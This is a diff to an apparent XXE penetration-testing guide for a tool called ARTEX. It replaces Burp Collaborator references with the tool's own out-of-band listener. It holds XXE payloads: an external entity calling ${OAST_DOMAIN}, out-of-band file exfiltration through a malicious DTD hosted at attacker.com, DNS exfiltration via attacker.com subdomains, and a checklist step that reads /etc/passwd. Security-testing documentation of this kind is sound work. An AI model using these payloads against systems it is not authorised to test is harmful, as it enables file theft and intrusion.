@@ -43,12 +43,12 @@ Some HTML→PDF tools (wkhtmltopdf, PrinceXML) execute SSRF via embedded URLs bu
 
 Use when direct entity reflection fails (server parses but doesn't echo entity content):
 
-### Step 1: Blind detection
+### Step 1: Blind detection (via ARTEX `listener_start` / `oast_token`)
 ```xml
-<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://BURP_COLLABORATOR/">]>
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://${OAST_DOMAIN}/xxe-probe">]>
 <root>&xxe;</root>
 ```
-DNS/HTTP hit to collaborator → confirms XXE (even if no file content returned).
+Check `listener_sessions` for DNS/HTTP hit → confirms XXE (even if no file content returned).
 
 ### Step 2: OOB file exfiltration via attacker-hosted DTD
 **Attacker's server hosts a malicious DTD** at `http://attacker.com/evil.dtd`:
@@ -234,7 +234,7 @@ Use DNS-only OOB via `SYSTEM "file://HASH.attacker.com"` — no HTTP required, D
 □ Find XML input point (or JSON→XML transformation)
 □ Send basic entity: <!ENTITY xxe "test"> → &xxe; in body → does "test" reflect?
 □ If yes → file read: SYSTEM "file:///etc/passwd"
-□ If no reflection → OOB test via Collaborator URL
+□ If no reflection → OOB test via ARTEX `listener_start` / `oast_token` (`${OAST_DOMAIN}`)
 □ If OOB hit → set up attacker DTD for file exfiltration
 □ Try SVG upload with XXE
 □ Try Content-Type: application/xml on JSON endpoints
